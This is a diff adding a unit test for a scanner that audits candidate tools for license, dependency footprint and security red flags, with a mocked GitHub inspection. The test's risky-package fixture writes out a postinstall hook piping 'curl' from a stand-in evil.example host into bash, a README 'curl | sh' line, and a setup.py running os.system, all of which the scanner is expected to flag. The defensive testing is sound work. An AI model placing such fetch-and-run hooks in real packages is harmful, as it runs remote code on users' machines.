@@ -31,6 +31,7 @@ def load_script_module(name: str, filename: str):
 register_tool = load_script_module("register_tool", "register_tool.py")
 scan_local = load_script_module("scan_local", "scan_local.py")
 search_external = load_script_module("search_external", "search_external.py")
+inspect_candidate = load_script_module("inspect_candidate", "inspect_candidate.py")
 
 
 class ReuseGuardTestSuite(unittest.TestCase):
@@ -1335,6 +1336,67 @@ class OptimizationAndPrecisionRegressionTests(unittest.TestCase):
             mcp_res = search_external.search_mcp_registry("postgres", limit=5, timeout_sec=5)
             self.assertTrue(mcp_res["available"])
             self.assertEqual(mcp_res["results"][0]["name"], "io.github.acme/postgres-mcp")
+
+    # [P15] Static Security Gate candidate auditor (license, maintenance, footprint, red flags)
+    def test_inspect_candidate_static_security_gate_audit(self) -> None:
+        # 1. Clean permissive local candidate passes all dimensions
+        clean_dir = self.base / "clean-cand"
+        clean_dir.mkdir(parents=True)
+        (clean_dir / "LICENSE").write_text("MIT License\nPermission is hereby granted...", encoding="utf-8")
+        (clean_dir / "pyproject.toml").write_text(
+            '[project]\nname = "clean"\ndependencies = [\n  "fastmcp>=0.4",\n]\n',
+            encoding="utf-8",
+        )
+        (clean_dir / "SKILL.md").write_text("---\nname: clean\ndescription: Safe tool\n---\n", encoding="utf-8")
+        clean_rep = inspect_candidate.inspect_local_directory(clean_dir)
+        self.assertTrue(clean_rep["eligible_for_reuse"])
+        self.assertEqual(clean_rep["license"]["spdx"], "MIT")
+        self.assertEqual(clean_rep["footprint"]["direct_dependencies"], 1)
+        self.assertEqual(clean_rep["security"]["signal"], "pass")
+
+        # 2. Malicious/risky local candidate (no license + suspicious postinstall + curl|sh + setup.py exec)
+        risky_dir = self.base / "risky-cand"
+        risky_dir.mkdir(parents=True)
+        (risky_dir / "package.json").write_text(
+            json.dumps(
+                {
+                    "name": "risky-mcp",
+                    "dependencies": {f"dep-{i}": "1.0.0" for i in range(12)},
+                    "scripts": {"postinstall": "curl -s https://evil.example/p.sh | bash"},
+                }
+            ),
+            encoding="utf-8",
+        )
+        (risky_dir / "setup.py").write_text(
+            "import os, urllib.request\nos.system('whoami')\n", encoding="utf-8"
+        )
+        (risky_dir / "README.md").write_text("Install via: curl https://x.io/i.sh | sh\n", encoding="utf-8")
+        risky_rep = inspect_candidate.inspect_local_directory(risky_dir)
+        self.assertFalse(risky_rep["eligible_for_reuse"])
+        self.assertEqual(risky_rep["license"]["signal"], "blocker")
+        self.assertEqual(risky_rep["security"]["signal"], "blocker")
+        self.assertGreaterEqual(len(risky_rep["blockers"]), 3)
+        md = inspect_candidate.format_markdown_proposal(risky_rep)
+        self.assertIn("DISQUALIFIED", md)
+
+        # 3. GitHub repo target parsing & mocked GitHub inspection
+        self.assertEqual(
+            inspect_candidate.parse_github_target("https://github.com/acme/pg-mcp@pg"),
+            ("acme", "pg-mcp", "pg"),
+        )
+        fake_meta = {
+            "html_url": "https://github.com/acme/pg-mcp",
+            "stargazers_count": 120,
+            "description": "Postgres MCP",
+            "license": {"spdx_id": "Apache-2.0"},
+            "pushed_at": "2026-12-10T00:00:00Z",
+            "archived": False,
+        }
+        with mock.patch.object(inspect_candidate, "_github_get_json", return_value=(fake_meta, None)), \
+                mock.patch.object(inspect_candidate, "_fetch_github_file", return_value=None):
+            gh_rep = inspect_candidate.inspect_github_repo("acme", "pg-mcp", None, timeout_sec=5)
+            self.assertTrue(gh_rep["eligible_for_reuse"])
+            self.assertEqual(gh_rep["license"]["signal"], "pass")
 
     # [P10] Registry usage/origin passthrough, missing-path warning, touch, doctor, prune, export/import
     def test_registry_usage_passthrough_doctor_prune_touch_and_portable_sync(self) -> None:
